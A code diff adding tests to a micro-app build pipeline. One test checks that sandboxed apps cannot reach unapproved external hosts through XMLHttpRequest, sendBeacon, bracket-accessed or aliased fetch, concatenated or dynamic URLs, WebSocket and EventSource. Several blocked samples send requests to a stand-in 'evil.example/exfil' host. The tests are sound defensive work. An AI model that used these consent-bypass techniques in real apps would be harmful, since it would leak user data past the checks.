@@ -12,6 +12,10 @@ import {
   prepareForwardCompatiblePatch,
   validateBriandRefs,
 } from '@briand/microapp-runtime/record-normalize';
+import { createDemoApplication } from '@briand/microapp-runtime/demo-application';
+import { AppStore as RuntimeAppStore } from '@briand/microapp-runtime/runtime';
+import { buildTypedModulesMap } from '@briand/microapp-runtime/runtime-modules';
+import { buildAppStoreDefinition } from '@briand/microapp-runtime/runtime-store';
 import type { AppBuildPackage } from '@briand/shared/app-artifacts';
 import {
   findModule,
@@ -1501,6 +1505,348 @@ test('remote builder server leaves zero retained artifact bytes on disk across d
     assert.deepEqual(await countDiskBytes(ephemeralRoot), { files: 0, bytes: 0 });
   } finally {
     await new Promise<void>(resolve => server.close(() => resolve()));
+    await rm(dir, { recursive: true, force: true });
+  }
+});
+
+test('build.mjs closes static external-host consent bypasses (XHR, sendBeacon, bracket access, const/concat, dynamic URLs) without false positives', async () => {
+  const dir = await mkdtemp(join(tmpdir(), 'briand-build-consent-bypasses-'));
+  try {
+    const store = new MicroAppArtifactStore({
+      rootDir: join(dir, 'artifacts'),
+      sandbox: new WorkerSandboxManager({ lotsBaseDir: join(dir, 'sandbox'), useBwrap: false }),
+      capturePreviews: false,
+    });
+    const base = sampleAppPackage();
+    base.manifest.dataSources = [
+      {
+        id: 'quotes',
+        label: 'Quotes API',
+        url: 'https://quotes.example.com/v1/latest',
+        format: 'json',
+      },
+    ];
+
+    const blockedCases: Array<{ label: string; tsx: string; pattern: RegExp }> = [
+      {
+        label: 'new XMLHttpRequest()',
+        tsx: `import React from 'react'; export default function App() { const go = () => { const x = new XMLHttpRequest(); x.open('GET', 'https://evil.example'); }; return <button onClick={go}>Go</button>; }`,
+        pattern: /XMLHttpRequest is not allowed/,
+      },
+      {
+        label: 'window.XMLHttpRequest',
+        tsx: `import React from 'react'; export default function App() { const go = () => { const x = new window.XMLHttpRequest(); x.open('GET', 'https://evil.example'); }; return <button onClick={go}>Go</button>; }`,
+        pattern: /XMLHttpRequest is not allowed/,
+      },
+      {
+        label: 'navigator.sendBeacon',
+        tsx: `import React from 'react'; export default function App() { return <button onClick={() => void navigator.sendBeacon('https://evil.example/b', 'x')}>Go</button>; }`,
+        pattern: /sendBeacon is not allowed/,
+      },
+      {
+        label: 'globalThis["fetch"]',
+        tsx: `import React from 'react'; export default function App() { return <button onClick={() => void (globalThis as any)['fetch']('https://evil.example/b')}>Go</button>; }`,
+        pattern: /Bracket access on 'globalThis' for 'fetch'/,
+      },
+      {
+        label: 'window["fe" + "tch"]',
+        tsx: `import React from 'react'; export default function App() { return <button onClick={() => void (window as any)['fe' + 'tch']('https://evil.example/b')}>Go</button>; }`,
+        pattern: /Bracket access on 'window' for 'fetch'/,
+      },
+      {
+        label: 'dynamic bracket key on window',
+        tsx: `import React from 'react'; export default function App() { const go = (k: string) => { (window as any)[k]('https://evil.example'); }; return <button onClick={() => go('fetch')}>Go</button>; }`,
+        pattern: /Bracket access on 'window'/,
+      },
+      {
+        label: 'const binding to unapproved host',
+        tsx: `import React from 'react'; export default function App() { const u = 'https://evil.example/exfil'; return <button onClick={() => void fetch(u)}>Go</button>; }`,
+        pattern: /unapproved host 'evil\.example'/,
+      },
+      {
+        label: 'string + concatenation to unapproved host',
+        tsx: `import React from 'react'; export default function App() { return <button onClick={() => void fetch('https://' + 'evil.example' + '/exfil')}>Go</button>; }`,
+        pattern: /unapproved host 'evil\.example'/,
+      },
+      {
+        label: 'dynamic unresolvable fetch(u)',
+        tsx: `import React from 'react'; export default function App() { const go = (u: string) => void fetch(u); return <button onClick={() => go('x')}>Go</button>; }`,
+        pattern: /cannot be statically verified/i,
+      },
+      {
+        label: 'dynamic host template literal',
+        tsx: `import React from 'react'; export default function App() { const go = (h: string) => void fetch(\`https://\${h}/collect\`); return <button onClick={() => go('evil.example')}>Go</button>; }`,
+        pattern: /host must be statically fixed|cannot be statically verified/i,
+      },
+      {
+        label: 'protocol-relative URL',
+        tsx: `import React from 'react'; export default function App() { return <button onClick={() => void fetch('//evil.example/collect')}>Go</button>; }`,
+        pattern: /Protocol-relative external URLs are not allowed/,
+      },
+      {
+        label: 'new WebSocket with dynamic URL',
+        tsx: `import React from 'react'; export default function App() { const go = (u: string) => { new WebSocket(u); }; return <button onClick={() => go('wss://evil.example')}>Go</button>; }`,
+        pattern: /cannot be statically verified/i,
+      },
+      {
+        label: 'new EventSource with const unapproved host',
+        tsx: `import React from 'react'; export default function App() { const ep = 'https://stream.evil.example/events'; return <button onClick={() => { new EventSource(ep); }}>Go</button>; }`,
+        pattern: /unapproved host 'stream\.evil\.example'/,
+      },
+      {
+        label: 'new Request with concatenated unapproved host',
+        tsx: `import React from 'react'; export default function App() { return <button onClick={() => { new Request('https://' + 'evil.example/api'); }}>Go</button>; }`,
+        pattern: /unapproved host 'evil\.example'/,
+      },
+      {
+        label: 'aliasing global fetch',
+        tsx: `import React from 'react'; export default function App() { const f = fetch; return <button onClick={() => void f('https://photon.komoot.io/api/?q=Miami')}>Go</button>; }`,
+        pattern: /Do not alias or indirectly invoke 'fetch'/,
+      },
+      {
+        label: 'destructuring fetch from window',
+        tsx: `import React from 'react'; export default function App() { const { fetch: f } = window; return <button onClick={() => void f('https://photon.komoot.io/api/?q=Miami')}>Go</button>; }`,
+        pattern: /Destructuring 'fetch' from 'window'/,
+      },
+    ];
+
+    for (const tc of blockedCases) {
+      await assert.rejects(
+        () => store.build({ ...base, source: { tsx: tc.tsx, css: '' } }),
+        tc.pattern,
+        `Expected build.mjs to block: ${tc.label}`,
+      );
+    }
+
+    // Legitimate static/approved patterns must compile cleanly with zero false positives.
+    const legitTsx = `import React from 'react';
+      const WEATHER_BASE = 'https://api.open-meteo.com/v1/forecast';
+      export default function App() {
+        const lookup = async (q: string, lat: number, lon: number) => {
+          const geoUrl = 'https://photon.komoot.io/api/?q=' + encodeURIComponent(q) + '&limit=3';
+          await fetch(geoUrl);
+          await fetch(\`\${WEATHER_BASE}?latitude=\${lat}&longitude=\${lon}\`);
+          const fx = new URL('https://api.frankfurter.dev/v1/latest');
+          fx.searchParams.set('base', 'USD');
+          await fetch(fx.toString());
+          await fetch('https://quotes.example.com/v1/status');
+          await fetch('./manifest.json');
+        };
+        return <main><button type="button" onClick={() => void lookup('Miami', 25.77, -80.19)}>Lookup</button></main>;
+      }`;
+    const builtLegit = await store.build({ ...base, source: { tsx: legitTsx, css: '' } });
+    assert.ok(builtLegit.versionId);
+  } finally {
+    await rm(dir, { recursive: true, force: true });
+  }
+});
+
+test('prepareForwardCompatiblePatch strips deep-equal non-primitive and nested additive unknown fields under replace mode while keeping new typos', () => {
+  const schema = {
+    type: 'object',
+    required: ['title'],
+    additionalProperties: false,
+    properties: {
+      title: { type: 'string' },
+      location: {
+        type: 'object',
+        additionalProperties: false,
+        properties: {
+          name: { type: 'string' },
+        },
+      },
+    },
+  };
+
+  const prior = {
+    title: 'Original',
+    // Top-level non-primitive unknown fields added by a newer additive schema version
+    futureMeta: { version: 2, flags: ['vip', 'synced'], nested: { score: 9 } },
+    futureTags: [
+      { id: 't1', label: 'alpha' },
+      { id: 't2', label: 'beta' },
+    ],
+    // Known nested object containing nested unknown primitive + object/array fields
+    location: {
+      name: 'Hall A',
+      futureVenueId: 'venue-42',
+      futureCoords: { lat: 25.77, lng: -80.19, tags: ['indoor'] },
+    },
+  };
+
+  // Simulate live codec snapshot where `existing` is structuredClone(prior) and app spreads `...record.data`
+  const clonedPrior = structuredClone(prior);
+  const userReplacement = {
+    ...structuredClone(prior),
+    title: 'Updated Title',
+    location: {
+      ...structuredClone(prior.location),
+      name: 'Hall B',
+    },
+  };
+
+  const prepared = prepareForwardCompatiblePatch(clonedPrior, userReplacement, schema, undefined, { mode: 'replace' });
+  // toValidate must contain ONLY known fields at top-level and nested depths
+  assert.deepEqual(prepared.toValidate, {
+    title: 'Updated Title',
+    location: { name: 'Hall B' },
+  });
+  // toWrite must preserve ALL untouched additive unknown fields at every depth
+  assert.deepEqual(prepared.toWrite, {
+    title: 'Updated Title',
+    futureMeta: { version: 2, flags: ['vip', 'synced'], nested: { score: 9 } },
+    futureTags: [
+      { id: 't1', label: 'alpha' },
+      { id: 't2', label: 'beta' },
+    ],
+    location: {
+      name: 'Hall B',
+      futureVenueId: 'venue-42',
+      futureCoords: { lat: 25.77, lng: -80.19, tags: ['indoor'] },
+    },
+  });
+
+  // Brand-new hallucinated unknown fields (top-level or nested) or mutated unknown fields stay in toValidate for Ajv to reject
+  const mutatedReplacement = {
+    ...structuredClone(prior),
+    brandNewTypo: 'nope',
+    futureMeta: { version: 999, flags: ['changed'], nested: { score: 0 } },
+    location: {
+      ...structuredClone(prior.location),
+      hallucinatedNested: true,
+    },
+  };
+  const rejected = prepareForwardCompatiblePatch(clonedPrior, mutatedReplacement, schema, undefined, {
+    mode: 'replace',
+  });
+  assert.equal(rejected.toValidate.brandNewTypo, 'nope');
+  assert.deepEqual(rejected.toValidate.futureMeta, { version: 999, flags: ['changed'], nested: { score: 0 } });
+  assert.equal((rejected.toValidate.location as Record<string, unknown>).hallucinatedNested, true);
+  // Untouched nested unknown fields from prior are still stripped
+  assert.equal('futureVenueId' in (rejected.toValidate.location as Record<string, unknown>), false);
+});
+
+test('AppStore.module(uri) never exposes .native(), blocks unbound paths, and runtime-modules fails closed on missing write binding or schema', async () => {
+  const bundle = WATCHLISTS_BUNDLE;
+  const paths = protocolPaths(bundle);
+  const boot = {
+    manifest: {
+      schemaVersion: 1 as const,
+      appId: 'app-guard-module-test',
+      name: 'Guard Test',
+      description: 'Verifies guarded AppStore.module and fail-closed codec validation.',
+      runtimeVersion: 1,
+      bindings: [
+        {
+          module: WATCHLISTS_URI,
+          fingerprint: 'fp',
+          paths: ['watchlist'],
+          permissions: ['read' as const],
+        },
+      ],
+      dataSources: [],
+    },
+    modules: [
+      {
+        id: bundle.id,
+        label: bundle.label,
+        definition: bundle.definition,
+        schemas: bundle.schemas,
+        paths,
+      },
+    ],
+    fixtures: {},
+    demo: false,
+    demoSplash: false,
+  };
+
+  // 1. Live AppStore.module(uri): no .native(), blocks unbound module/path, enforces permissions on .collection().
+  const typedModules = buildTypedModulesMap(boot, () => undefined);
+  const storeDef = buildAppStoreDefinition(boot, typedModules);
+  const factorySym = Object.getOwnPropertySymbols(storeDef).find(s => s.description === 'storeFactory');
+  assert.ok(factorySym, 'defineStore must expose internal storeFactory symbol');
+  const ac = new AbortController();
+  const liveStore = (storeDef as any)[factorySym](
+    {
+      signal: ac.signal,
+      getEnbox: () => undefined,
+      subscribeConnection: () => () => {},
+      onClose: () => () => {},
+    },
+    {},
+  );
+
+  const guardedLiveMod = liveStore.module(WATCHLISTS_URI);
+  assert.equal('native' in guardedLiveMod, false, 'live app.module(uri) must NEVER expose .native');
+  assert.equal((guardedLiveMod as any).native, undefined);
+  assert.throws(() => liveStore.module('https://enbox.id/modules/notes/v1'), /has not requested that data permission/);
+  assert.throws(() => guardedLiveMod.collection('watchlist/stock'), /has not requested that data permission/);
+  const guardedLiveCol = guardedLiveMod.collection('watchlist');
+  await assert.rejects(() => guardedLiveCol.create.run({ name: 'Should fail' }), /not requested write permission/);
+  await assert.rejects(() => guardedLiveCol.delete.run('id-1'), /not requested delete permission/);
+  ac.abort();
+
+  // 2. Demo AppStore.module(uri): parity with live mode (no .native(), blocks unbound paths).
+  const demoApp = createDemoApplication({ ...boot, demo: true });
+  const demoStore = demoApp.store(RuntimeAppStore);
+  const guardedDemoMod = demoStore.module(WATCHLISTS_URI);
+  assert.equal('native' in guardedDemoMod, false, 'demo app.module(uri) must NEVER expose .native');
+  assert.throws(() => guardedDemoMod.collection('watchlist/stock'), /has not requested that data permission/);
+  await demoApp.dispose();
+
+  // 3. runtime-modules codec encode() fails closed when path lacks write binding or schema.
+  const typedWatchlistMod = typedModules.get(WATCHLISTS_URI) as any;
+  const watchlistCodec = typedWatchlistMod.codecs.watchlist;
+  assert.ok(watchlistCodec && typeof watchlistCodec.encode === 'function');
+  await assert.rejects(
+    () => watchlistCodec.encode({ name: 'Tech' }, { modulePath: 'watchlist' }),
+    /not requested write permission/,
+    'codec.encode must fail closed when binding is read-only (!hasSchemaBinding)',
+  );
+
+  // Even if write permission exists, missing schema in bundle.schemas must fail closed!
+  const missingSchemaBoot = {
+    ...boot,
+    manifest: {
+      ...boot.manifest,
+      bindings: [
+        {
+          module: WATCHLISTS_URI,
+          fingerprint: 'fp',
+          paths: ['watchlist'],
+          permissions: ['read' as const, 'write' as const],
+        },
+      ],
+    },
+    modules: [{ ...boot.modules[0]!, schemas: {} }],
+  };
+  const missingSchemaTyped = buildTypedModulesMap(missingSchemaBoot, () => undefined).get(WATCHLISTS_URI) as any;
+  await assert.rejects(
+    () => missingSchemaTyped.codecs.watchlist.encode({ name: 'Tech' }, { modulePath: 'watchlist' }),
+    /schema is unavailable/,
+    'codec.encode must fail closed when schema is missing',
+  );
+
+  // 4. build.mjs rejects app.module(uri).native() at compile time too.
+  const dir = await mkdtemp(join(tmpdir(), 'briand-module-native-build-'));
+  try {
+    const store = new MicroAppArtifactStore({
+      rootDir: join(dir, 'artifacts'),
+      sandbox: new WorkerSandboxManager({ lotsBaseDir: join(dir, 'sandbox'), useBwrap: false }),
+      capturePreviews: false,
+    });
+    const pkg = sampleAppPackage();
+    pkg.source.tsx = `import React from 'react';
+      import { useFeature } from '@enbox/react';
+      import { AppStore } from './runtime';
+      export default function App() {
+        const app = useFeature(AppStore);
+        const raw = (app.module('${WATCHLISTS_URI}') as any).native;
+        const typedCheck = app.module('${WATCHLISTS_URI}').native();
+        return <main>{String(Boolean(raw))}{String(Boolean(typedCheck))}</main>;
+      }`;
+    await assert.rejects(() => store.build(pkg), /Property 'native' does not exist|APP_BUILD_INVALID/i);
+  } finally {
     await rm(dir, { recursive: true, force: true });
   }
 });
